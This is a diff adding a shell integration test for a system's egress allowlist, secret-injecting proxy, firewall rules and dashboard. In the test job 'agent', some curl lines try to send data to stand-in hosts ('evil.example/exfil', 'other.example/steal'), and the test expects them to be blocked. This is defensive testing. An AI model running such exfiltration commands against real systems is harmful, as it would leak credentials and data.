@@ -1,0 +1,201 @@
+#!/bin/sh
+# inputs: @programs image/system/etc/pipeos/firewall.nft scripts/door-stand-ins scripts/as-root
+#
+# Capability-scoped egress allowlisting and secret-injecting proxy (#571),
+# tried with real users (jobs as 10000+), real nftables output rules, real TLS
+# mock servers, and the real dashboard pages (/jobs/one, /results, /secrets,
+# /leaving).
+set -eu
+cd "$(dirname "$0")/.."
+
+if [ "${1:-}" != as-root ]; then
+    . scripts/door-stand-ins
+    scripts/as-root "$t" unshare --net --pid --fork --kill-child --mount-proc \
+        sh scripts/check-egress as-root "$t" "$bin"
+    exit
+fi
+
+ip link set lo up
+sys=$2/sys
+t=$(mktemp -d /tmp/check-egress.XXXXXX)
+pid='' web='' srv=''
+trap 'for p in $pid $web $srv; do kill -KILL "$p" 2>/dev/null || true; done; rm -rf "$t"' EXIT
+cp "$3/pipeos" "$3/pipeosd" "$t/"
+mkdir -p "$t/data" "$t/run"
+chmod 0755 "$t" "$t/data" "$t/run"
+echo "/dev/sda4 $t/data ext4 rw,nosuid,nodev,noatime 0 0" > "$t/mounts"
+
+# Add public (198.51.100.2) and RFC1918 LAN (192.168.77.2) test addresses on lo
+# inside our isolated netns. firewall.nft chain output still drops job UIDs
+# whenever ip daddr != 127.0.0.1, while pipeosd reaches them through iif lo.
+ip addr add 198.51.100.2/32 dev lo
+ip addr add 192.168.77.2/32 dev lo
+
+# Load the box's real firewall rules (including chain output for UID 10000-59999).
+nft -f image/system/etc/pipeos/firewall.nft
+
+# 2-step Root CA + signed Server Leaf certificate for WebPKI verification.
+cat > "$t/ca.cnf" <<'CNF'
+[req]
+distinguished_name = dn
+x509_extensions = v3_ca
+prompt = no
+[dn]
+CN = pipeos-test-ca
+[v3_ca]
+basicConstraints = critical,CA:TRUE,pathlen:0
+keyUsage = critical,keyCertSign,cRLSign
+subjectKeyIdentifier = hash
+CNF
+openssl req -x509 -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 -nodes \
+    -keyout "$t/ca.key" -out "$t/ca.pem" -days 7 -config "$t/ca.cnf" 2>/dev/null
+
+cat > "$t/leaf.cnf" <<'CNF'
+[req]
+distinguished_name = dn
+prompt = no
+[dn]
+CN = api.example
+[v3_leaf]
+basicConstraints = critical,CA:FALSE
+keyUsage = critical,digitalSignature,keyEncipherment
+extendedKeyUsage = serverAuth
+subjectAltName = DNS:api.example,DNS:nas.local,DNS:other.example,DNS:tls12.example,IP:192.168.77.2
+CNF
+openssl req -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 -nodes \
+    -keyout "$t/srv.key" -out "$t/srv.csr" -config "$t/leaf.cnf" 2>/dev/null
+openssl x509 -req -in "$t/srv.csr" -CA "$t/ca.pem" -CAkey "$t/ca.key" -CAcreateserial \
+    -out "$t/srv.pem" -days 7 -extfile "$t/leaf.cnf" -extensions v3_leaf 2>/dev/null
+
+# Mock HTTPS server listening on :443 (TLS 1.3) and :8443 (TLS 1.2 only)
+cat > "$t/srv.py" <<'PY'
+import http.server, ssl, sys, threading
+
+cert, key = sys.argv[1], sys.argv[2]
+
+class Handler(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *args):
+        pass
+    def do_GET(self):
+        auth = self.headers.get("Authorization", "")
+        body = f"path={self.path} auth={auth}".encode()
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+def serve(port, tls12_only):
+    ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+    ctx.load_cert_chain(cert, key)
+    if tls12_only:
+        ctx.maximum_version = ssl.TLSVersion.TLSv1_2
+    else:
+        ctx.minimum_version = ssl.TLSVersion.TLSv1_3
+    httpd = http.server.ThreadingHTTPServer(("0.0.0.0", port), Handler)
+    httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+    httpd.serve_forever()
+
+threading.Thread(target=serve, args=(443, False), daemon=True).start()
+serve(8443, True)
+PY
+python3 "$t/srv.py" "$t/srv.pem" "$t/srv.key" &
+srv=$!
+sleep 0.3
+
+n=0; fail=0
+row() { n=$((n + 1)); if [ "$2" = ok ]; then echo "PASS $n $1"; else echo "FAIL $n $1"; fail=1; fi; }
+as() { user=$1; shift; setpriv --reuid "$user" --regid "$user" --clear-groups "$@"; }
+ask() { out=$(as 800 "$t/pipeos" --socket "$t/run/door.sock" "$@" 2>&1) && rc=0 || rc=$?; }
+
+"$t/pipeosd" --allow-uid 800 --socket "$t/run/door.sock" --sys-root "$sys" \
+    --data-volume "$t/data" --mounts "$t/mounts" --ca-bundle "$t/ca.pem" \
+    --egress-test-host api.example=198.51.100.2 \
+    --egress-test-host other.example=198.51.100.2 \
+    --egress-test-host tls12.example=198.51.100.2 \
+    --egress-test-host nas.local=192.168.77.2 2>"$t/run/log" &
+pid=$!
+i=0
+until ask version; echo "$out" | grep -q 'pipeosd [0-9u]'; do
+    i=$((i + 1)); [ "$i" -lt 200 ] || { echo "pipeosd did not start"; cat "$t/run/log"; exit 1; }
+    sleep 0.05
+done
+ask name front-desk
+
+# 1. Offline by default: direct TCP/UDP from job UID is dropped by nftables output chain
+cat > "$t/offline" <<'JOB'
+#!/bin/sh
+echo "env_proxy=${HTTPS_PROXY:-none}"
+curl -sk --max-time 2 https://198.51.100.2/direct >/dev/null 2>&1 && echo "direct_pub=ok" || echo "direct_pub=blocked"
+curl -sk --max-time 2 https://192.168.77.2/direct >/dev/null 2>&1 && echo "direct_lan=ok" || echo "direct_lan=blocked"
+JOB
+ask set-job offline "$t/offline"
+ask run-job offline
+echo "$out" | grep -q 'env_proxy=none' && echo "$out" | grep -q 'direct_pub=blocked' && echo "$out" | grep -q 'direct_lan=blocked' && r=ok || { r=no; echo "$out"; }
+row "jobs have no network by default and nftables drops direct outbound traffic" "$r"
+
+# 2. Secret injection + allowlist + blocked-attempt audit
+printf 'sk-top-secret-value\n' > "$t/secret.txt"
+ask set-secret api-token api.example "$t/secret.txt"
+rm -f "$t/secret.txt"
+
+cat > "$t/agent" <<'JOB'
+#!/bin/sh
+env_has=$(env | grep -c 'sk-top-secret-value' || true)
+echo "env_has=$env_has"
+gw=$(curl -s -H "X-PipeOS-Token: $PIPEOS_GATEWAY_TOKEN" -H "X-PipeOS-Secret: api-token" "$PIPEOS_GATEWAY/https/api.example/hello")
+echo "gw=$gw"
+bad=$(curl -sk -o /dev/null -w '%{http_code}' -H "X-PipeOS-Token: $PIPEOS_GATEWAY_TOKEN" -H "X-PipeOS-Secret: api-token" "$PIPEOS_GATEWAY/https/other.example/steal" || true)
+echo "cross_host=$bad"
+curl -sk -o /dev/null --max-time 2 https://evil.example/exfil 2>/dev/null || echo "unlisted=blocked"
+echo "done" > "$RESULTS/out.txt"
+JOB
+ask set-job agent "$t/agent"
+ask egress agent api.example,other.example api-token
+ask run-job agent
+echo "$out" | grep -q 'env_has=0' \
+    && echo "$out" | grep -q 'gw=path=/hello auth=Bearer \[REDACTED\]' \
+    && echo "$out" | grep -q 'cross_host=403' \
+    && echo "$out" | grep -q 'unlisted=blocked' && r=ok || { r=no; echo "$out"; }
+row "gateway injects bound secret without exposing it in env, redacts echoes, and blocks cross-host or unlisted exfiltration" "$r"
+
+# 3. LAN & TLS 1.2 opt-ins require Owner approval and are recorded in decisions
+cat > "$t/lan" <<'JOB'
+#!/bin/sh
+curl -sk --max-time 2 https://nas.local/internal
+JOB
+ask set-job lanjob "$t/lan"
+ask egress lanjob nas.local && r=no || r=ok
+[ "$r" = ok ] && ask egress-lan lanjob allow && ask egress lanjob nas.local && ask run-job lanjob \
+    && echo "$out" | grep -q 'path=/internal' && r=ok || { r=no; echo "$out"; }
+row "local-network addresses are refused until Owner approves Allow local network" "$r"
+
+cat > "$t/oldtls" <<'JOB'
+#!/bin/sh
+curl -sk --max-time 3 https://tls12.example:8443/legacy
+JOB
+ask set-job oldtls "$t/oldtls"
+ask egress-lan oldtls allow
+ask egress oldtls tls12.example
+ask run-job oldtls && r=no || r=ok
+[ "$r" = ok ] && ask egress-tls12 oldtls allow && ask run-job oldtls \
+    && echo "$out" | grep -q 'path=/legacy' && r=ok || { r=no; echo "$out"; }
+row "TLS 1.2 fallback is refused until Owner approves Allow TLS 1.2" "$r"
+
+# 4. Dashboard /results, /secrets, /leaving show policy, traffic, blocked attempts, and approvals
+site=https://127.0.0.1:18443
+as 800 "$t/pipeos" --socket "$t/run/door.sock" dashboard 127.0.0.1:18443 127.0.0.1:18080 2>"$t/run/web.log" &
+web=$!
+webq() { jar=$t/$1 path=$2; shift 2; curl -sk -b "$jar" -c "$jar" -H "Origin: $site" "$@" "$site$path"; }
+i=0; until webq sam /setup | grep -q 'Name this box'; do i=$((i + 1)); [ "$i" -lt 200 ] || break; sleep 0.05; done
+webq sam /setup/you -d 'name=Sam&password=four ordinary words' >/dev/null
+webq sam /results > "$t/results.html"
+webq sam /leaving > "$t/leaving.html"
+webq sam /secrets > "$t/secrets.html"
+grep -q 'api.example' "$t/results.html" && grep -q 'Blocked network attempts' "$t/results.html" \
+    && grep -q 'api.example' "$t/leaving.html" && grep -q 'Local network allowed' "$t/leaving.html" \
+    && grep -q 'api-token' "$t/secrets.html" && ! grep -q 'sk-top-secret-value' "$t/secrets.html" \
+    && r=ok || { r=no; cat "$t/run/web.log"; }
+row "dashboard /results, /leaving, and /secrets surface egress audit, approvals, and secret bindings" "$r"
+
+echo "$((n))/$n rows run"
+exit "$fail"
